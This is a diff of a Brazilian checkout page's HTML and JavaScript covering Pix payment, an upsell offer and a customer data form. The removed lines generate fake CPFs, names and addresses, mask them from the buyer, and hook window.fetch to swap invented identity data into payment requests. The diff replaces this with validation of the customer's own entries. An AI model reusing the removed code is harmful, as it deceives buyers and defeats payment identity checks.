@@ -154,7 +154,7 @@ if (!$itemsData) { $itemsData = []; }
         <div class="bg-white mt-2 p-4"><div style="background:#fff;margin-top:8px;padding:14px 16px;"><div style="font-size:13px;font-weight:800;color:#161823;margin-bottom:10px;display:flex;align-items:center;gap:6px;"><span style="width:4px;height:14px;background:#fe2c55;border-radius:2px;"></span>🔥 Aproveite e adicione ao pedido</div><div id="oferta-fo_r3ak7biwb6" style="border:1.5px dashed #fe2c55;border-radius:12px;padding:12px;margin-bottom:10px;background:#fff8f9;"><div style="font-size:12px;font-weight:700;color:#161823;margin-bottom:8px;">🎁 OFERTA ESPECIAL - Adicione ao seu pedido</div><div style="display:flex;gap:12px;align-items:center;"><img src="https://p16-oec-sg.ibyteimg.com/tos-alisg-i-aphluv4xwc-sg/56327a546f3c441a82f813f21480185a~tplv-aphluv4xwc-resize-webp:1080:1080.webp?dr=15582&amp;t=555f072d&amp;ps=933b5bde&amp;shp=c940a200&amp;shcp=9b759fb9&amp;idc=my&amp;from=3376456192" onerror="this.src='data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='64' height='64'><rect width='100%25' height='100%25' fill='%23f4f4f5'/><text x='50%25' y='55%25' font-size='24' fill='%23bbb' text-anchor='middle' font-family='sans-serif'>?</text></svg>'" style="width:60px;height:60px;border-radius:8px;object-fit:cover;flex-shrink:0;"><div style="flex:1;min-width:0;"><div style="font-size:13px;font-weight:700;color:#161823;overflow:hidden;text-overflow:ellipsis;white-space:nowrap;">Leve +1 Kit (COR ALEATÓRIA)</div><div style="font-size:14px;font-weight:800;color:#fe2c55;margin-top:2px;">R$ 24,90</div></div></div><button type="button" style="width:100%;margin-top:10px;background:#fe2c55;color:#fff;border:0;padding:10px;border-radius:8px;font-weight:700;font-size:13px;cursor:pointer;" data-fo-price="24.9" data-fo-title="Leve%20%2B1%20Kit%20(COR%20ALEAT%C3%93RIA)" data-fo-image="https%3A%2F%2Fp16-oec-sg.ibyteimg.com%2Ftos-alisg-i-aphluv4xwc-sg%2F56327a546f3c441a82f813f21480185a~tplv-aphluv4xwc-resize-webp%3A1080%3A1080.webp%3Fdr%3D15582%26amp%3Bt%3D555f072d%26amp%3Bps%3D933b5bde%26amp%3Bshp%3Dc940a200%26amp%3Bshcp%3D9b759fb9%26amp%3Bidc%3Dmy%26amp%3Bfrom%3D3376456192" data-fo-label="SIM!%20Quero%20adicionar" onclick="acceptFunnelOffer(this)">SIM! Quero adicionar</button></div></div><h3 class="font-bold text-[15px] mb-4 text-textDark">Resumo do pedido</h3><div class="flex justify-between text-[14px] mb-2"><span class="text-textDark font-medium flex items-center gap-1">Subtotal do produto <svg width="10" height="10" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M18 15l-6-6-6 6"/></svg></span><span class="text-textDark font-medium">R$ <span id="summary-subtotal">0,00</span></span></div><div class="pl-0 mb-4 space-y-2"><div class="flex justify-between text-[13px] text-gray-500"><span class="ml-4">Preço original</span><span>R$ <span id="summary-original">0,00</span></span></div><div class="flex justify-between text-[13px] text-gray-500"><span class="ml-4">Desconto no produto</span><span class="text-[#fe2c55]">- R$ <span id="summary-disc-prod">0,00</span></span></div><div class="flex justify-between text-[13px] text-gray-500"><span class="ml-4">Cupons de vendedor</span><span class="text-[#fe2c55]">- R$ 17,50</span></div><div class="flex justify-between text-[13px] text-gray-500"><span class="ml-4">Cupons da Loja Oficial</span><span class="text-[#fe2c55]">- R$ 17,50</span></div></div><div class="flex justify-between text-[14px] mb-2"><span class="text-textDark font-medium flex items-center gap-1">Subtotal do envio <svg width="10" height="10" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M18 15l-6-6-6 6"/></svg></span><span class="text-textDark font-medium">R$ <span id="summary-shipping-subtotal">30,30</span></span></div><div class="pl-0 mb-6 space-y-2"><div class="flex justify-between text-[13px] text-gray-500"><span class="ml-4">Taxa de envio</span><span>R$ <span id="summary-shipping-fee">70,30</span></span></div><div class="flex justify-between text-[13px] text-gray-500"><span class="ml-4">Desconto de envio</span><span class="text-[#fe2c55]">- R$ 40,00</span></div></div><div class="flex justify-between items-start mb-1"><span class="font-bold text-[16px] text-textDark">Total</span><div class="text-right"><span class="font-bold text-[16px] text-textDark">R$ <span id="summary-total">0,00</span></span><p class="text-[11px] text-gray-400 mt-0.5">Impostos inclusos</p></div></div></div>
         <div class="h-2 bg-bgGray"></div>
         <div class="bg-white p-4"><h3 class="font-bold text-[14px] mb-3 text-textDark">Forma de pagamento</h3>
-            <div id="payment-pix-option" class="flex justify-between items-center py-3 border-b border-gray-100 cursor-pointer" onclick="selectPaymentMethod('pix')"><div class="flex items-center gap-3"><div class="w-6 h-6 flex items-center justify-center"><img src="https://guiadeferramenta.com/img/pix.png" alt="Pix" class="w-full h-full object-contain"></div><span class="text-[14px] font-medium text-textDark">Pix</span></div><div class="w-5 h-5 rounded-full border-2 border-gray-300 flex items-center justify-center" id="radio-pix-circle"><div class="w-2.5 h-2.5 rounded-full bg-[#32BCAD]"></div></div></div>
+            <div id="payment-pix-option" class="flex justify-between items-center py-3 border-b border-gray-100 cursor-pointer" onclick="selectPaymentMethod('pix')"><div class="flex items-center gap-3"><div class="w-6 h-6 flex items-center justify-center"><img src="img/pix.png" alt="Pix" class="w-full h-full object-contain"></div><span class="text-[14px] font-medium text-textDark">Pix</span></div><div class="w-5 h-5 rounded-full border-2 border-gray-300 flex items-center justify-center" id="radio-pix-circle"><div class="w-2.5 h-2.5 rounded-full bg-[#32BCAD]"></div></div></div>
             <div id="payment-card-option" class="flex justify-between items-center py-3 cursor-pointer" onclick="selectPaymentMethod('card')"><div class="flex items-center gap-3"><span class="text-[18px] font-light text-gray-400">+</span><div class="flex flex-col"><span class="text-[14px] font-medium text-textDark">Cartao de credito</span><div class="flex items-center gap-1.5 mt-1"><svg width="26" height="16" viewBox="0 0 36 24"><circle cx="12" cy="12" r="10" fill="#EB001B"/><circle cx="24" cy="12" r="10" fill="#F79E1B"/><path d="M18 4.5a9.9 9.9 0 0 0-3.5 7.5c0 3 1.3 5.7 3.5 7.5a9.9 9.9 0 0 0 3.5-7.5c0-3-1.3-5.7-3.5-7.5z" fill="#FF5F00"/></svg><svg width="40" height="14" viewBox="0 0 100 32"><path d="M38.3 0L24.8 32h-9.7L8.4 6.4c-.4-1.5-.7-2-1.9-2.6C4.2 2.8 1.5 1.9 0 1.4l.3-1.4h15.6c2 0 3.8 1.3 4.2 3.6l3.9 20.5L35 0h3.3zm12.2 0l-7.6 32h-9L41.4 0h9.1zm28.9 21.5c0-8.4-11.6-8.9-11.5-12.6 0-1.1 1.1-2.3 3.5-2.6 1.2-.2 4.4-.3 8.1 1.5l1.4-6.7C79.3.5 77.3 0 74.8 0c-8.7 0-14.9 4.6-14.9 11.3 0 4.9 4.4 7.7 7.8 9.3 3.5 1.7 4.6 2.8 4.6 4.3 0 2.3-2.8 3.4-5.3 3.4-4.5.1-7.1-1.2-9.2-2.2l-1.6 7.5c2.1 1 6 1.8 10 1.9 9.3 0 15.4-4.6 15.4-11.7zm23 10.5h8.1L103.6 0h-7.5c-1.7 0-3.1 1-3.7 2.5L81.7 32h9.3l1.8-5.1h11.4l1.1 5.1z" fill="#1A1F71"/></svg><svg width="30" height="12" viewBox="0 0 60 24"><rect width="60" height="24" rx="3" fill="#FFCB05"/><text x="30" y="17" font-size="14" font-weight="bold" text-anchor="middle" fill="#000">elo</text></svg><svg width="28" height="18" viewBox="0 0 40 26"><rect width="40" height="26" rx="3" fill="#016FD0"/><text x="20" y="18" font-size="9" font-weight="bold" text-anchor="middle" fill="#fff">AMEX</text></svg></div><span class="text-[11px] text-gray-500 mt-0.5">Pague em ate 11 parcelas</span></div></div><svg class="text-gray-400" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M9 18l6-6-6-6"/></svg></div>
             
 
@@ -193,17 +193,18 @@ if (!$itemsData) { $itemsData = []; }
         <header class="bg-white px-4 py-4 flex items-center justify-between sticky top-0 z-10"><button onclick="closeAddressScreen()" class="p-2 -ml-2"><svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M15 18l-6-6 6-6"/></svg></button><h1 class="font-bold text-[17px] text-textDark">Adicionar o novo endereço</h1><div class="w-8"></div></header>
         <form id="full-address-form" onsubmit="saveAddressOverlay(event)" class="px-4 pb-32 pt-2">
             <p class="addr-section-title">Informações de contato</p>
-            <div class="addr-input-group"><input type="text" name="name" id="ov-name" placeholder="Nome e sobrenome" class="addr-input" required></div>
-            <div class="flex items-center border-b border-gray-200"><span class="text-[15px] text-gray-900 mr-3 py-3 min-w-[60px]">BR +55</span><div class="h-6 w-[1px] bg-gray-200 mx-2"></div><input type="tel" name="phone" id="ov-phone" placeholder="Número de telefone" class="w-full py-3 bg-transparent text-[15px] outline-none" inputmode="numeric" maxlength="16" oninput="maskPhoneBR(this)" required></div>
-            <div class="addr-input-group"><input type="email" name="email" id="ov-email" placeholder="E-mail" class="addr-input"></div>
+            <div class="addr-input-group"><input type="text" name="name" id="ov-name" placeholder="Nome e sobrenome" class="addr-input" autocomplete="name" required></div>
+            <div class="flex items-center border-b border-gray-200"><span class="text-[15px] text-gray-900 mr-3 py-3 min-w-[60px]">BR +55</span><div class="h-6 w-[1px] bg-gray-200 mx-2"></div><input type="tel" name="phone" id="ov-phone" placeholder="Número de telefone" class="w-full py-3 bg-transparent text-[15px] outline-none" inputmode="numeric" maxlength="16" autocomplete="tel-national" oninput="maskPhoneBR(this)" required></div>
+            <div class="addr-input-group"><input type="email" name="email" id="ov-email" placeholder="E-mail" class="addr-input" autocomplete="email" required></div>
+            <div class="addr-input-group"><input type="text" name="cpf" id="ov-cpf" placeholder="CPF (somente números)" class="addr-input" inputmode="numeric" maxlength="14" autocomplete="off" oninput="maskCPF(this)" required></div>
             <p class="addr-section-title">Informações de endereço</p>
-            <div class="addr-input-group"><input type="text" name="zip" id="ov-zip" placeholder="CEP/Código postal" class="addr-input" inputmode="numeric" maxlength="9" oninput="maskCEP(this)" required onblur="fetchCep(this.value)"></div>
+            <div class="addr-input-group"><input type="text" name="zip" id="ov-zip" placeholder="CEP/Código postal" class="addr-input" inputmode="numeric" maxlength="9" autocomplete="postal-code" oninput="maskCEP(this)" required onblur="fetchCep(this.value)"></div>
             <div class="flex gap-4 border-b border-gray-200"><div class="w-1/3 py-1 relative"><select name="state" id="ov-state" class="w-full bg-transparent text-[15px] outline-none appearance-none text-gray-700 h-full py-3" required><option value="" disabled selected>Estado/UF</option><option value="SP">SP</option><option value="RJ">RJ</option><option value="MG">MG</option><option value="RS">RS</option><option value="PR">PR</option><option value="BA">BA</option><option value="SC">SC</option><option value="GO">GO</option><option value="PE">PE</option><option value="CE">CE</option><option value="PA">PA</option><option value="MT">MT</option><option value="MA">MA</option><option value="ES">ES</option><option value="PB">PB</option><option value="AM">AM</option><option value="RN">RN</option><option value="AL">AL</option><option value="PI">PI</option><option value="MS">MS</option><option value="DF">DF</option><option value="SE">SE</option><option value="RO">RO</option><option value="TO">TO</option><option value="AC">AC</option><option value="AP">AP</option><option value="RR">RR</option></select><svg class="absolute right-0 top-4 w-4 h-4 text-gray-400 pointer-events-none" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M6 9l6 6 6-6"/></svg></div><div class="w-2/3 py-1"><input type="text" name="city" id="ov-city" placeholder="Cidade" class="w-full bg-transparent text-[15px] outline-none h-full py-3" required></div></div>
             <div class="addr-input-group"><input type="text" name="neighborhood" id="ov-neighborhood" placeholder="Bairro/Distrito" class="addr-input" required></div>
             <div class="addr-input-group"><input type="text" name="street" id="ov-street" placeholder="Endereço" class="addr-input" required></div>
             <div class="addr-input-group"><input type="text" name="number" id="ov-number" placeholder="Nº da residência. Use &quot;s/n&quot; se nenhum" class="addr-input" required></div>
             <div class="addr-input-group"><input type="text" name="complement" id="ov-complement" placeholder="Apartamento, bloco, unidade etc. (opcional)" class="addr-input"></div>
-            <div class="fixed bottom-0 left-0 w-full bg-white border-t border-gray-200 p-4 pb-8 z-50"><p class="text-[11px] text-gray-500 text-center mb-3 leading-tight">Leia a <span class="font-bold">Política de privacidade da Loja Oficial</span> para saber mais sobre como usamos suas informações pessoais.</p><button type="submit" class="w-full bg-[#fe2c55] text-white font-bold py-3 rounded-md text-[16px] shadow-sm active:bg-[#e0244a]">Salvar</button></div>
+            <div class="fixed bottom-0 left-0 w-full bg-white border-t border-gray-200 p-4 pb-8 z-50"><p id="ov-error" role="alert" class="hidden text-[13px] text-[#fe2c55] text-center font-medium mb-2"></p><p class="text-[11px] text-gray-500 text-center mb-3 leading-tight">Leia a <span class="font-bold">Política de privacidade da Loja Oficial</span> para saber mais sobre como usamos suas informações pessoais.</p><button type="submit" class="w-full bg-[#fe2c55] text-white font-bold py-3 rounded-md text-[16px] shadow-sm active:bg-[#e0244a]">Salvar</button></div>
         </form>
     </div>
     <div id="screen-card-form" class="hidden-screen fixed inset-0 z-50 bg-white overflow-y-auto">
@@ -253,7 +254,7 @@ if (!$itemsData) { $itemsData = []; }
             </div>
         </div>
         <div class="mx-4 -mt-5 bg-white rounded-2xl shadow-lg border border-gray-100 p-5">
-            <div class="flex items-center gap-2 mb-4"><div class="w-7 h-7 flex items-center justify-center"><img src="https://guiadeferramenta.com/img/pix.png" alt="Pix" class="w-full h-full object-contain"></div><span class="font-bold text-[18px] tracking-wide text-textDark">PIX</span></div>
+            <div class="flex items-center gap-2 mb-4"><div class="w-7 h-7 flex items-center justify-center"><img src="img/pix.png" alt="Pix" class="w-full h-full object-contain"></div><span class="font-bold text-[18px] tracking-wide text-textDark">PIX</span></div>
             <p class="text-[24px] font-bold text-textDark mb-5 overflow-hidden whitespace-nowrap text-ellipsis" id="pix-code-text">Gerando...</p>
             <textarea id="pix-code-raw" class="hidden"></textarea>
             <button onclick="copyPixCode()" id="btn-copy" class="w-full bg-[#fe2c55] text-white font-bold py-3.5 rounded-lg flex items-center justify-center gap-2 text-[16px]"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="9" y="9" width="13" height="13" rx="2" ry="2"/><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"/></svg>Copiar</button>
@@ -324,9 +325,7 @@ if (!$itemsData) { $itemsData = []; }
             setVal('total-savings', formatMoney(totalSavings));
         }
         function formatMoney(val) { return val.toLocaleString('pt-BR', { minimumFractionDigits: 2, maximumFractionDigits: 2 }); }
-        let addrFilled = false; // true somente quando ha um endereco valido (real ou auto)
-        let leadIsAuto = false; // true quando os dados foram gerados automaticamente (nao salvar lead)
-        const AUTO_FILL_ENABLED = true;
+        let addrFilled = false; // true somente depois que o cliente salva os proprios dados (nome, telefone, e-mail, CPF e endereco)
         // Cross-domain attribution do TikTok Ads: quando o clique no anuncio acontece
         // numa Presell/Advertorial (outro dominio) e o cliente e redirecionado para
         // este checkout, o TikTok propaga o ttclid (Click ID) na URL de destino e/ou
@@ -345,79 +344,64 @@ if (!$itemsData) { $itemsData = []; }
             }
             return { ttclid: ttclid, ttp: ttp };
         }
-        // --- Geradores de dados aleatorios (nunca repetem o mesmo CPF) ---
-        (function(){
-            if (window.__chkSanitizeInstalled) return; window.__chkSanitizeInstalled = true;
-            function chkAscii(s){ s = String(s == null ? '' : s); try { s = s.normalize('NFD'); } catch(e) {} return s.replace(/[\u0300-\u036f]/g, '').replace(/[^\x20-\x7E]/g, ''); }
-            function chkCpfOk(d){ if (!/^\d{11}$/.test(d) || /^(\d)\1{10}$/.test(d)) return false; for (var t = 9; t < 11; t++) { var s = 0; for (var i = 0; i < t; i++) s += parseInt(d.charAt(i), 10) * (t + 1 - i); var r = (s * 10) % 11; if (r === 10) r = 0; if (r !== parseInt(d.charAt(t), 10)) return false; } return true; }
-            function chkCpfGen(){ var n = []; for (var i = 0; i < 9; i++) n.push(Math.floor(Math.random() * 9)); for (var t = 9; t < 11; t++) { var s = 0; for (var j = 0; j < t; j++) s += n[j] * (t + 1 - j); var r = (s * 10) % 11; if (r === 10) r = 0; n.push(r); } return n.join(''); }
-            function chkCpf(v){ var d = String(v == null ? '' : v).replace(/\D/g, ''); return chkCpfOk(d) ? d : chkCpfGen(); }
-            function chkName(v){ var s = chkAscii(v).replace(/[^A-Za-z ]+/g, ' ').replace(/\s+/g, ' ').trim().substring(0, 60).trim(); if (!s) return 'Cliente Convidado'; s = s.toLowerCase().replace(/(^|\s)([a-z])/g, function(m, a, b){ return a + b.toUpperCase(); }); if (s.indexOf(' ') === -1) s += ' Silva'; return s; }
-            function chkEmail(v, name){ var e = chkAscii(v).toLowerCase().replace(/\s+/g, '').replace(/[^a-z0-9._%+@-]/g, ''); if (e.length <= 80 && /^[a-z0-9._%+-]+@[a-z0-9-]+(\.[a-z0-9-]+)+$/.test(e)) return e; var base = String(name || 'cliente').toLowerCase().replace(/[^a-z]/g, '').substring(0, 12) || 'cliente'; return base + (100 + Math.floor(Math.random() * 99900)) + '@gmail.com'; }
-            function chkPhone(v){ var d = String(v == null ? '' : v).replace(/\D/g, '').replace(/^0+/, ''); if (d.length > 11 && d.substring(0, 2) === '55') d = d.substring(2); if (d.length > 11) d = d.substring(0, 11); if (d.length === 10 && /[6-9]/.test(d.charAt(2))) d = d.substring(0, 2) + '9' + d.substring(2); if (d.length === 11 && parseInt(d.substring(0, 2), 10) >= 11 && d.charAt(2) === '9' && !/^(\d)\1{10}$/.test(d)) return d; return '11999999999'; }
-            window.chkSanitizePayload = function(p){
-                if (!p || typeof p !== 'object') return p;
-                var c = (p.customer && typeof p.customer === 'object') ? p.customer : {};
-                var name = chkName(c.name);
-                c.name = name; c.email = chkEmail(c.email, name); c.phone = chkPhone(c.phone);
-                p.customer = c;
-                p.cpf = chkCpf(p.cpf);
-                if (typeof p.amount === 'string') p.amount = parseFloat(p.amount.replace(',', '.')) || 0;
-                return p;
-            };
-            var origFetch = window.fetch;
-            window.fetch = function(url, opts){
-                try {
-                    if (typeof url === 'string' && url.indexOf('processar_pagamento.php') !== -1 && opts && typeof opts.body === 'string') {
-                        var parsed = JSON.parse(opts.body);
-                        opts = Object.assign({}, opts, { body: JSON.stringify(window.chkSanitizePayload(parsed)) });
-                    }
-                } catch(e) {}
-                return origFetch.call(this, url, opts);
-            };
-        })();
-        function _rand(a){ return a[Math.floor(Math.random()*a.length)]; }
-        function _digs(n){ var s=''; for(var i=0;i<n;i++) s+=Math.floor(Math.random()*10); return s; }
-        function gerarCPFValido(){ var n=[]; for(var i=0;i<9;i++) n.push(Math.floor(Math.random()*9)); var d1=0; for(var i=0;i<9;i++) d1+=n[i]*(10-i); d1=11-(d1%11); if(d1>=10) d1=0; n.push(d1); var d2=0; for(var i=0;i<10;i++) d2+=n[i]*(11-i); d2=11-(d2%11); if(d2>=10) d2=0; n.push(d2); return n.join(''); }
-        var _NOMES=['Ana','Bruno','Carla','Diego','Eduarda','Felipe','Gabriela','Henrique','Isabela','Joao','Karina','Lucas','Mariana','Nathan','Olivia','Pedro','Rafaela','Thiago','Vanessa','Yuri','Beatriz','Caio','Larissa','Rodrigo'];
-        var _SOBRE=['Silva','Souza','Oliveira','Santos','Pereira','Lima','Costa','Rodrigues','Almeida','Nascimento','Carvalho','Gomes','Martins','Rocha','Ribeiro','Alves','Barbosa','Ferreira','Araujo','Mendes'];
-        var _RUAS=['Rua das Flores','Avenida Brasil','Rua Sao Joao','Travessa Santa Luzia','Rua XV de Novembro','Avenida Getulio Vargas','Rua Sete de Setembro','Rua do Comercio','Alameda dos Anjos','Rua Projetada','Rua Marechal Deodoro','Avenida das Nacoes'];
-        var _BAIRROS=['Centro','Jardim America','Vila Nova','Bela Vista','Boa Vista','Sao Jose','Santa Monica','Cidade Nova','Parque das Arvores','Industrial','Jardim Paulista','Vila Mariana'];
-        var _CIDADES_UF=[['Sao Paulo','SP'],['Rio de Janeiro','RJ'],['Belo Horizonte','MG'],['Curitiba','PR'],['Porto Alegre','RS'],['Salvador','BA'],['Fortaleza','CE'],['Recife','PE'],['Belem','PA'],['Goiania','GO']];
-        var _DDD=['11','21','31','41','51','71','81','85','91','62'];
-        function gerarDadosCheckout(){
-            var key='used_autofill_data', used; try{ used=JSON.parse(localStorage.getItem(key)||'[]'); }catch(e){ used=[]; }
-            var d, tent=0;
-            do{
-                var cid = (window.__geoCity ? [window.__geoCity, window.__geoUf||_rand(_CIDADES_UF)[1]] : _rand(_CIDADES_UF));
-                var ddd=_rand(_DDD);
-                d={ nome:_rand(_NOMES)+' '+_rand(_SOBRE), cpf:gerarCPFValido(), ddd:ddd, telefone:ddd+'9'+_digs(8), cep:_digs(8), rua:_rand(_RUAS), numero:String(Math.floor(Math.random()*1990)+10), bairro:_rand(_BAIRROS), cidade:cid[0], uf:cid[1] };
-                d.email=d.nome.toLowerCase().replace(/[^a-z]/g,'')+_digs(3)+'@gmail.com';
-                tent++;
-            } while(used.indexOf(d.cpf)!==-1 && tent<25);
-            used.push(d.cpf); if(used.length>500) used=used.slice(-500);
-            try{ localStorage.setItem(key,JSON.stringify(used)); }catch(e){}
-            return d;
+        // --- Dados do cliente: sempre os que o PROPRIO cliente digita ---
+        // Nada aqui e gerado, mascarado ou substituido: se um dado estiver faltando ou
+        // invalido, o cliente e avisado e corrige antes de gerar o pagamento.
+        function soDigitos(v) { return String(v == null ? '' : v).replace(/\D/g, ''); }
+        function cpfValido(v) {
+            var d = soDigitos(v);
+            if (d.length !== 11 || /^(\d)\1{10}$/.test(d)) return false;
+            for (var t = 9; t < 11; t++) {
+                var s = 0;
+                for (var i = 0; i < t; i++) s += parseInt(d.charAt(i), 10) * (t + 1 - i);
+                var r = (s * 10) % 11; if (r === 10) r = 0;
+                if (r !== parseInt(d.charAt(t), 10)) return false;
+            }
+            return true;
         }
-        function aplicarAutoFillV1(){
-            var d=gerarDadosCheckout();
-            var set=function(id,v){ var e=document.getElementById(id); if(e) e.value=v; };
-            var cepFmt=d.cep.replace(/^(\d{5})(\d{3})$/,'$1-$2');
-            var telFmt='('+d.ddd+') '+d.telefone.substring(2,7)+'-'+d.telefone.substring(7);
-            set('ov-name',d.nome); set('ov-phone',telFmt); set('ov-email',d.email); set('ov-zip',cepFmt);
-            var st=document.getElementById('ov-state'); if(st){ for(var i=0;i<st.options.length;i++){ if(st.options[i].value===d.uf){ st.value=d.uf; break; } } }
-            set('ov-city',d.cidade); set('ov-neighborhood',d.bairro); set('ov-street',d.rua); set('ov-number',d.numero);
-            var cpfEl=document.getElementById('chk-cpf'); if(cpfEl) cpfEl.value=d.cpf;
-            // Os dados reais gerados vao para os campos ocultos (payload do pagamento),
-            // mas na TELA so mostramos mascarado com asteriscos + cidade/UF, para o
-            // cliente nao ver um nome/endereco que nao e o dele.
-            document.getElementById('disp-name').innerText='*****';
-            document.getElementById('disp-phone').innerText='(+55) ** *****-**';
-            document.getElementById('disp-full').innerText='*********, **, '+d.cidade+(d.uf?', '+d.uf:'')+', *****-***';
-            document.getElementById('btn-add-address-container').classList.add('hidden');
-            document.getElementById('address-display-container').classList.remove('hidden');
-            addrFilled=true;
-            leadIsAuto=true; // dados gerados: nao devem virar lead de recuperacao
+        function telefoneValido(v) {
+            var d = soDigitos(v);
+            if (d.length > 11 && d.indexOf('55') === 0) d = d.substring(2);
+            if (d.length !== 10 && d.length !== 11) return false;
+            if (parseInt(d.substring(0, 2), 10) < 11) return false;
+            if (d.length === 11 && d.charAt(2) !== '9') return false;
+            return !/^(\d)\1+$/.test(d);
+        }
+        function emailValido(v) { v = String(v || '').trim(); return v.length <= 100 && /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/.test(v); }
+        function nomeValido(v) {
+            var n = String(v || '').trim().replace(/\s+/g, ' ');
+            return n.length >= 5 && n.indexOf(' ') > 0 && /^[A-Za-zÀ-ÖØ-öø-ÿ' .-]+$/.test(n);
+        }
+        function lerDadosCliente() {
+            var v = function (id) { var e = document.getElementById(id); return e ? String(e.value || '').trim() : ''; };
+            return {
+                name: v('ov-name').replace(/\s+/g, ' '), phone: v('ov-phone'), email: v('ov-email').toLowerCase(), cpf: soDigitos(v('ov-cpf')),
+                zip: soDigitos(v('ov-zip')), state: v('ov-state'), city: v('ov-city'), neighborhood: v('ov-neighborhood'),
+                street: v('ov-street'), number: v('ov-number'), complement: v('ov-complement')
+            };
+        }
+        // Retorna '' quando esta tudo certo, ou a mensagem do primeiro problema encontrado.
+        function validarCliente(d) {
+            if (!nomeValido(d.name)) return 'Informe seu nome completo (nome e sobrenome).';
+            if (!telefoneValido(d.phone)) return 'Informe um telefone valido com DDD.';
+            if (!emailValido(d.email)) return 'Informe um e-mail valido.';
+            if (!cpfValido(d.cpf)) return 'CPF invalido. Confira os numeros digitados.';
+            if (d.zip.length !== 8) return 'Informe um CEP valido (8 digitos).';
+            if (!d.state || !d.city || !d.neighborhood || !d.street || !d.number) return 'Preencha o endereco completo (estado, cidade, bairro, rua e numero).';
+            return '';
+        }
+        function mostrarErroCliente(msg) {
+            var el = document.getElementById('ov-error');
+            if (!el) return;
+            el.innerText = msg || '';
+            if (msg) el.classList.remove('hidden'); else el.classList.add('hidden');
+        }
+        // Confere os dados digitados antes de gerar o pagamento. Se algo faltar, abre a tela de dados com o aviso.
+        function garantirDadosCliente() {
+            var msg = validarCliente(lerDadosCliente());
+            if (msg) { mostrarErroCliente(msg); openAddressScreen(); return false; }
+            mostrarErroCliente('');
+            return true;
         }
         function openAddressScreen() { document.getElementById('screen-address-overlay').classList.remove('hidden-screen'); }
         function closeAddressScreen() { document.getElementById('screen-address-overlay').classList.add('hidden-screen'); }
@@ -440,30 +424,42 @@ if (!$itemsData) { $itemsData = []; }
              }, 2000);
              setTimeout(() => { window.location.href = upsellUrl; }, 3500);
         }
-        function saveAddressOverlay(e) { e.preventDefault(); const name = document.getElementById('ov-name').value; const phone = document.getElementById('ov-phone').value; const street = document.getElementById('ov-street').value; const number = document.getElementById('ov-number').value; const bairro = document.getElementById('ov-neighborhood').value; const city = document.getElementById('ov-city').value; const state = document.getElementById('ov-state').value; const cep = document.getElementById('ov-zip').value; if (name && street) { addrFilled = true; leadIsAuto = false; document.getElementById('disp-name').innerText = name; document.getElementById('disp-phone').innerText = '(+55) ' + phone; document.getElementById('disp-full').innerText = `${street}, ${number}, ${bairro}, ${city}, ${state}, ${cep}`; document.getElementById('btn-add-address-container').classList.add('hidden'); document.getElementById('address-display-container').classList.remove('hidden'); closeAddressScreen(); } }
+        function saveAddressOverlay(e) {
+            e.preventDefault();
+            var d = lerDadosCliente();
+            var msg = validarCliente(d);
+            if (msg) { mostrarErroCliente(msg); return; }
+            mostrarErroCliente('');
+            document.getElementById('chk-cpf').value = d.cpf;
+            addrFilled = true;
+            var cepFmt = d.zip.replace(/^(\d{5})(\d{3})$/, '$1-$2');
+            document.getElementById('disp-name').innerText = d.name;
+            document.getElementById('disp-phone').innerText = '(+55) ' + d.phone;
+            document.getElementById('disp-full').innerText = d.street + ', ' + d.number + ', ' + d.neighborhood + ', ' + d.city + ', ' + d.state + ', ' + cepFmt;
+            document.getElementById('btn-add-address-container').classList.add('hidden');
+            document.getElementById('address-display-container').classList.remove('hidden');
+            closeAddressScreen();
+        }
         async function fetchCep(cep) { cep = cep.replace(/\D/g, ''); if(cep.length === 8) { try { const r = await fetch(`https://viacep.com.br/ws/${cep}/json/`); const d = await r.json(); if(!d.erro) { document.getElementById('ov-street').value = d.logradouro; document.getElementById('ov-neighborhood').value = d.bairro; document.getElementById('ov-city').value = d.localidade; document.getElementById('ov-state').value = d.uf; } } catch(e){} } }
         function toggleCPFForm() { document.getElementById('btn-add-cpf-container').classList.add('hidden'); document.getElementById('cpf-form-container').classList.remove('hidden'); }
-        function maskCPF(i) { let v = i.value.replace(/\D/g, ""); v = v.replace(/(\d{3})(\d)/, "$1.$2"); v = v.replace(/(\d{3})(\d)/, "$1.$2"); v = v.replace(/(\d{3})(\d)/, "$1.$2"); v = v.replace(/(\d{3})(\d{1,2})$/, "$1-$2"); i.value = v.substring(0, 14); }
+        function maskCPF(i) { let v = i.value.replace(/\D/g, "").substring(0, 11); if (v.length > 9) v = v.replace(/^(\d{3})(\d{3})(\d{3})(\d{1,2}).*/, "$1.$2.$3-$4"); else if (v.length > 6) v = v.replace(/^(\d{3})(\d{3})(\d{1,3}).*/, "$1.$2.$3"); else if (v.length > 3) v = v.replace(/^(\d{3})(\d{1,3}).*/, "$1.$2"); i.value = v; }
         function maskCEP(i) { let v = i.value.replace(/\D/g, "").substring(0, 8); if (v.length > 5) v = v.replace(/^(\d{5})(\d{1,3}).*/, "$1-$2"); i.value = v; }
         function maskPhoneBR(i) { let v = i.value.replace(/\D/g, "").substring(0, 11); if (v.length > 10) v = v.replace(/^(\d{2})(\d{5})(\d{0,4}).*/, "($1) $2-$3"); else if (v.length > 6) v = v.replace(/^(\d{2})(\d{4})(\d{0,4}).*/, "($1) $2-$3"); else if (v.length > 2) v = v.replace(/^(\d{2})(\d{0,5}).*/, "($1) $2"); else if (v.length > 0) v = v.replace(/^(\d{0,2}).*/, "($1"); i.value = v; }
         async function processPayment() {
             const btn = document.getElementById('btn-pay'); 
             const oldText = btn.innerHTML; 
-            if (!addrFilled) {
-                if (AUTO_FILL_ENABLED) { aplicarAutoFillV1(); }
-                else { document.getElementById('modal-req-addr').classList.remove('hidden-screen'); return; }
-            }
+            if (!addrFilled) { document.getElementById('modal-req-addr').classList.remove('hidden-screen'); return; }
+            if (!garantirDadosCliente()) return;
             if (Date.now() - pageLoadTime < MIN_TIME_TO_INTERACT) return;
             const honeypot = document.getElementById('website-control');
